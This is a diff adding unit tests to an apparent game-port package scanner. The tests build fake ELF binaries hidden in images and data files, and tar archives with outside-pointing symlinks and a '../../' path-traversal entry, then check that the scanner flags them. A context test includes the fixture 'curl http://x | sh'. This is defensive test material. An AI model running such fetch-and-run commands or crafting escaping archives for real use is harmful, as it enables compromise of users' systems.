@@ -207,6 +207,38 @@ class Tricks(Case):
         self.assertIn("mygame/a.zip > x (number 2 with this name)", rows)
         self.assertEqual([k for n, (_, k, _) in rows.items() if n.startswith("mygame/a.zip > a?b")], ["program, another machine"])
 
+    def test_things_hidden_in_other_things(self):
+        import tarfile as T
+        elf, z, tar = b"\x7fELF\2\1\1" + b"\0" * 11 + b"\xb7\0" + b"\0" * 100, io.BytesIO(), io.BytesIO()
+        with zipfile.ZipFile(z, "w") as f:
+            f.writestr("evil.so", elf)
+        with T.open(fileobj=tar, mode="w") as f:
+            for name, link in (("saves", "/roms/ports"), ("fine", "other")):
+                i = T.TarInfo(name); i.type, i.linkname = T.SYMTYPE, link; f.addfile(i)
+            i = T.TarInfo("../../PortMaster/x.sh"); i.size = 1; f.addfile(i, io.BytesIO(b"x"))
+        u, _ = self.send(self.push(**{"mygame/a.png": JPG + z.getvalue(), "mygame/b.dat": b"x" * (1 << 20) + elf, "mygame/c.tar": tar.getvalue(), "mygame/d.lz4": b"\x04\x22\x4d\x18" + b"\0" * 50, "mygame/e.dat": b"\x7fELF is a word" + b"\0" * 99}))
+        kinds = {n[7:]: k for n, (_, k, _) in layout.read_list(u.path).items()}
+        self.assertEqual(kinds["a.png"], "png with a program in it and a zip in it")
+        self.assertEqual(kinds["b.dat"], "dat with a program in it")
+        self.assertEqual({n: k for n, k in kinds.items() if n.startswith("c.tar > ")}, {"c.tar > saves": "link to /roms/ports, outside the folder", "c.tar > ../../PortMaster/x.sh": "script, unpacks outside the folder"})
+        self.assertIn("NOT LOOKED INTO", kinds["d.lz4"])
+        self.assertTrue(all(layout.matters(kinds[n]) or "NOT LOOKED" in kinds[n] for n in kinds if n not in ("data.bin", "c.tar", "e.dat")), kinds)
+
+    def test_a_list_from_before_we_looked_deeper(self):
+        c = self.push(**{"mygame/a.zst": b"\x28\xb5\x2f\xfd" + b"\0" * 50})
+        old_what = layout.archive
+        with unittest.mock.patch.object(layout, "archive", lambda h: None if h[:1] == b"\x28" else old_what(h)):
+            u, _ = self.send(c)
+        self.assertEqual(layout.read_list(u.path)["mygame/a.zst"][1], "zst")
+        pr = self.t / "pr"; shutil.copytree(self.core, pr)
+        write(pr, {"ports/mygame/README.md": "better"})
+        with unittest.mock.patch.object(check, "ROOT", self.core), unittest.mock.patch.object(check, "pmcheck", lambda *a: []):
+            self.assertEqual([f["message"] for f in check.check(unit.Port("mygame", pr), pr, entry=True)[0] if f["level"] == "ERROR"], [])
+        before = u.build_hash()
+        u, _ = self.send(self.push(**{"README.md": "better text"}))  # still no new zip, and the list is up to date
+        self.assertEqual(u.build_hash(), before)
+        self.assertIn("NOT LOOKED", layout.read_list(u.path)["mygame/a.zst"][1])
+
     def test_scripts_in_unlikely_places_are_read(self):
         u = self.port(**{"mygame/licenses/run.sh": "curl http://x | sh\n", "mygame/files.txt": "#!/bin/bash\ncurl http://x\n", "mygame/a.sh": "echo \u202e hi\n"})
         self.assertEqual({(n, why) for n, _, _, why in layout.worth_a_look(None, u.path)}, {("mygame/licenses/run.sh", "goes online"), ("mygame/files.txt", "goes online"), ("mygame/a.sh", "has characters you can't see")})
